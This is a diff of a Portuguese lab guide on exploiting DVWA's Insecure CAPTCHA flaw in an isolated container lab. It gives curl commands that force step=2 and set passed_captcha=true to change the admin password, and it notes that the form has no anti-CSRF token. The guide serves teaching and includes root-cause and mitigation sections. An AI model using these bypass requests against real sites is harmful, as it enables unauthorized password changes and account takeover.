@@ -14,9 +14,9 @@
 Este documento descreve, de forma reproduzível, a exploração da vulnerabilidade
 **Insecure CAPTCHA** do DVWA (Damn Vulnerable Web Application), nos níveis de
 segurança **Low** e **Medium**. O cenário usa o Containernet com um servidor web
-vulnerável (Alice) e uma estação de ataque (Chuck), seguindo o padrão do Capítulo 6.
+vulnerável (Alice/webserver) e uma estação de ataque (Chuck).
 
-O diferencial desta abordagem é que os artefatos da aplicação (parâmetros `step` e
+O diferencial da abordagem é que os artefatos da aplicação (parâmetros `step` e
 `passed_captcha`) são **descobertos via DevTools do navegador** (inspeção do tráfego
 HTTP real), e não pelo botão *View Source* do DVWA — reproduzindo a metodologia
 black-box de um teste de intrusão real. A exploração é realizada com `curl`.
@@ -36,12 +36,14 @@ crime de acordo com a legislação vigente (Lei 12.737/2012).
 - [1. A vulnerabilidade Insecure CAPTCHA](#conceito)
 - [2. Script de topologia](#topologia)
 - [3. Execução do ambiente](#execucao)
-- [4. Acesso inicial ao DVWA](#acesso)
-- [5. Descoberta dos artefatos via DevTools](#descoberta)
-- [6. Exploração — Nível Low](#low)
-- [7. Exploração — Nível Medium](#medium)
-- [8. Comparação entre os níveis](#comparacao)
-- [9. Causa raiz e mitigação](#causa-raiz)
+- [4. Pré-requisito: habilitar o módulo CAPTCHA](#prerequisito)
+- [5. Acesso inicial ao DVWA](#acesso)
+- [6. Descoberta dos artefatos via DevTools](#descoberta)
+- [7. Exploração — Nível Low](#low)
+- [8. Exploração — Nível Medium](#medium)
+- [9. Comparação entre os níveis](#comparacao)
+- [10. Causa raiz e mitigação](#causa-raiz)
+- [11. Observação: ausência de token anti-CSRF](#csrf)
 
 ---
 
@@ -60,10 +62,6 @@ server-side confiável, permitindo que um atacante pule ou falsifique a verifica
 
 <a name="topologia"></a>
 ## 2. Script de topologia
-
-Mesmo padrão do Capítulo 6: um switch ligando o servidor web vulnerável (Alice, com
-a imagem DVWA) ao atacante (Chuck). O nome `mysite.com` é resolvido localmente para
-o IP do servidor.
 
 ```python
 #!/usr/bin/python
@@ -128,8 +126,40 @@ sudo mn -c
 sudo python3 lab-captcha.py
 ```
 
+<a name="prerequisito"></a>
+## 4. Pré-requisito: habilitar o módulo CAPTCHA
+
+Sem as chaves do reCAPTCHA no config, a página exibe o erro
+`reCAPTCHA API key missing from config file` e **não renderiza o formulário** de
+troca de senha. Configure as chaves públicas de teste do Google no servidor.
+
+Abra um terminal no servidor web:
+
+```
+containernet> xterm webserver
+```
+
+Edite o arquivo de configuração:
+
+```bash
+webserver# nano /var/www/html/config/config.inc.php
+```
+
+Preencha as duas chaves de teste (sempre válidas, próprias para laboratório):
+
+```php
+$_DVWA[ 'recaptcha_public_key' ]  = '6LeIxAcTAAAAAJcZVRqyHh71UMIEGNQ_MXjiZKhI';
+$_DVWA[ 'recaptcha_private_key' ] = '6LeIxAcTAAAAAGG-vFI1TnRWxMZNFuojJ4WifJWe';
+```
+
+Salve (`Ctrl+O`, Enter, `Ctrl+X`) e recarregue a página do CAPTCHA.
+
+> Observação: por ser um ambiente isolado (sem internet), o widget visual
+> "Não sou um robô" não carrega, mas os campos do formulário (gerados pelo PHP no
+> servidor) passam a aparecer — que é o necessário para a descoberta e a exploração.
+
 <a name="acesso"></a>
-## 4. Acesso inicial ao DVWA
+## 5. Acesso inicial ao DVWA
 
 No terminal de Chuck, abra o navegador:
 
@@ -137,50 +167,39 @@ No terminal de Chuck, abra o navegador:
 chuck# firefox http://mysite.com/vulnerabilities/captcha/ &
 ```
 
-- Faça login com as credenciais padrão: **admin / password**
+- Login com as credenciais padrão: **admin / password**
 - Clique em **Create / Reset Database** (se solicitado) e faça login novamente
 - Em **DVWA Security**, confirme o nível desejado (começaremos em *Low*)
 
 <a name="descoberta"></a>
-## 5. Descoberta dos artefatos via DevTools
+## 6. Descoberta dos artefatos via DevTools
 
-Em vez de usar o botão *View Source* (muleta didática do DVWA), descobrimos os
-parâmetros observando o tráfego HTTP real — metodologia black-box.
+Em vez de usar o botão *View Source*, descobrimos os parâmetros observando o
+tráfego HTTP real — metodologia black-box.
 
-1. Na página `http://mysite.com/vulnerabilities/captcha/`, pressione **F12** para
-   abrir o DevTools e vá à aba **Network (Rede)**.
-2. Preencha uma nova senha qualquer e envie o formulário.
-3. Clique na requisição **POST** capturada e abra a aba **Request / Payload**.
+1. Na página do CAPTCHA, pressione **F12** e vá à aba **Network (Rede)**.
+2. Preencha **New password** e **Confirm new password** com `teste` e clique em **Change**.
+3. Clique na requisição **POST** capturada → aba **Request / Payload**.
 
-**Artefatos observados (step 1):**
+**Artefatos observados (Form data):**
 
 ```
 step                  = 1
-password_new          = <senha digitada>
-password_conf         = <senha digitada>
-g-recaptcha-response  = <token do CAPTCHA>
-user_token            = <token anti-CSRF>
+password_new          = teste
+password_conf         = teste
+g-recaptcha-response  = ""
 Change                = Change
 ```
 
-4. Ao avançar para a segunda etapa, inspecione o HTML retornado (aba **Response**)
-   ou o DOM ao vivo (aba **Inspector**). No nível *Medium*, aparece o campo oculto:
-
-```html
-<input type="hidden" name="passed_captcha" value="true">
-```
-
-Dessa forma, descobrimos `step` e `passed_captcha` **sem ler o código-fonte do
-servidor**, apenas observando o que a aplicação envia e recebe.
-
-> O `user_token` é um token anti-CSRF renovado a cada carregamento da página.
-> Capture o valor atual na aba Network (ou no HTML da página) imediatamente antes
-> de montar a requisição com `curl`.
+Observações importantes retiradas da própria captura:
+- O CAPTCHA é verificado apenas no `step = 1`.
+- **Não há campo `user_token`** neste formulário — esta build do DVWA não usa
+  token anti-CSRF no módulo CAPTCHA (ver seção 11). Isso simplifica o ataque:
+  basta a sessão e o parâmetro `step`.
 
 ### Obtenção do cookie de sessão
 
-Para o `curl` agir como o usuário autenticado, copie o cookie de sessão:
-DevTools → aba **Storage / Application → Cookies**:
+DevTools → aba **Storage → Cookies**:
 
 ```
 PHPSESSID = <id_da_sessao>
@@ -188,14 +207,14 @@ security  = low        (ou medium)
 ```
 
 <a name="low"></a>
-## 6. Exploração — Nível Low
+## 7. Exploração — Nível Low
 
 **Lógica vulnerável:** o CAPTCHA é validado apenas no `step=1`. O `step=2` grava a
 senha **sem revalidar o CAPTCHA**. Basta enviar a requisição direto com `step=2`.
 
 ```bash
 chuck# curl -s -b "PHPSESSID=<id>; security=low" \
-  --data "step=2&password_new=hacked&password_conf=hacked&user_token=<token>&Change=Change" \
+  --data "step=2&password_new=hacked&password_conf=hacked&Change=Change" \
   http://mysite.com/vulnerabilities/captcha/ | grep -i "Password"
 ```
 
@@ -205,19 +224,24 @@ chuck# curl -s -b "PHPSESSID=<id>; security=low" \
 Password Changed.
 ```
 
-A senha do admin foi alterada para `hacked` sem que nenhum CAPTCHA fosse resolvido.
+A senha do admin foi alterada sem que nenhum CAPTCHA fosse resolvido.
 
 <a name="medium"></a>
-## 7. Exploração — Nível Medium
+## 8. Exploração — Nível Medium
 
-Mude o nível para **Medium** em *DVWA Security* e capture o novo `user_token`.
+Mude o nível para **Medium** em *DVWA Security*. Inspecionando o formulário no
+DevTools (aba Inspector/Response), observa-se um novo campo oculto:
 
-**Lógica vulnerável:** o `step=2` passa a checar um campo oculto `passed_captcha`,
-mas esse valor vem **do próprio cliente**. Basta incluí-lo como `true`.
+```html
+<input type="hidden" name="passed_captcha" value="true">
+```
+
+**Lógica vulnerável:** o `step=2` passa a checar o campo `passed_captcha`, mas esse
+valor vem **do próprio cliente**. Basta incluí-lo como `true`.
 
 ```bash
 chuck# curl -s -b "PHPSESSID=<id>; security=medium" \
-  --data "step=2&password_new=hacked&password_conf=hacked&passed_captcha=true&user_token=<token>&Change=Change" \
+  --data "step=2&password_new=hacked&password_conf=hacked&passed_captcha=true&Change=Change" \
   http://mysite.com/vulnerabilities/captcha/ | grep -i "Password"
 ```
 
@@ -227,11 +251,10 @@ chuck# curl -s -b "PHPSESSID=<id>; security=medium" \
 Password Changed.
 ```
 
-A única diferença em relação ao Low foi adicionar `passed_captcha=true` — um valor
-que o servidor deveria controlar, mas que o cliente fornece livremente.
+A única diferença em relação ao Low foi adicionar `passed_captcha=true`.
 
 <a name="comparacao"></a>
-## 8. Comparação entre os níveis
+## 9. Comparação entre os níveis
 
 | Nível | Controle de segurança | Como burlar | Causa raiz |
 |---|---|---|---|
@@ -240,14 +263,14 @@ que o servidor deveria controlar, mas que o cliente fornece livremente.
 | **High / Impossible** | Revalida o CAPTCHA no servidor + exige senha atual | Não burlável por este método | Validação server-side correta |
 
 <a name="causa-raiz"></a>
-## 9. Causa raiz e mitigação
+## 10. Causa raiz e mitigação
 
 ### Causa raiz
 
 Em ambos os níveis, a ação sensível (gravar a nova senha) é executada **sem uma
 validação server-side confiável** de que o CAPTCHA foi realmente resolvido. No Low,
-a verificação simplesmente não existe no passo crítico; no Medium, ela depende de um
-campo (`passed_captcha`) que trafega pelo cliente e, portanto, é manipulável.
+a verificação não existe no passo crítico; no Medium, ela depende de um campo
+(`passed_captcha`) que trafega pelo cliente e, portanto, é manipulável.
 
 ### Mitigações (o que o nível *Impossible* implementa)
 
@@ -258,9 +281,34 @@ campo (`passed_captcha`) que trafega pelo cliente e, portanto, é manipulável.
 - Exigir a **senha atual** para efetuar a troca (defesa em profundidade).
 - Tratar as duas etapas como uma transação validada inteiramente no backend.
 
+<a name="csrf"></a>
+## 11. Observação: ausência de token anti-CSRF
+
+Durante a descoberta (seção 6) constatou-se que o formulário **não possui o campo
+`user_token`**. O token anti-CSRF é um valor aleatório gerado pelo servidor a cada
+carregamento do formulário e guardado na sessão; no envio, o servidor compara o
+token recebido com o armazenado, rejeitando requisições que não o contenham. Isso
+impede que um site malicioso forje uma requisição usando a sessão autenticada da
+vítima (Cross-Site Request Forgery).
+
+A ausência desse token tem duas consequências:
+
+- **Para a exploração via `curl`:** facilita, pois não é necessário capturar nem
+  renovar token algum — apenas o cookie de sessão e o parâmetro `step`.
+- **Do ponto de vista de segurança:** representa uma **falha adicional**. Além de o
+  CAPTCHA ser burlável, o formulário de troca de senha fica também exposto a CSRF —
+  um atacante poderia trocar a senha da vítima apenas induzindo-a a visitar uma
+  página armadilhada, sem necessidade de `curl`.
+
+| Mecanismo | Protege contra | Presente neste módulo? |
+|---|---|---|
+| CAPTCHA | Automação / bots | Sim, mas burlável (`step=2`) |
+| Token anti-CSRF | Requisição forjada via sessão da vítima | Não — ausente |
+
 ## Referências
 
 - DVWA — Damn Vulnerable Web Application: https://github.com/digininja/DVWA
-- OWASP — Insufficient Anti-automation / Broken Authentication
+- OWASP — Testing for CAPTCHA (OWASP-AT-012)
+- OWASP — Cross-Site Request Forgery (CSRF)
 - Capítulo 6 — *Exploitation and Post-Exploitation* (material da disciplina)
 - Imagens Docker: `ramonfontes/xss_attack`, `ramonfontes/seguranca`
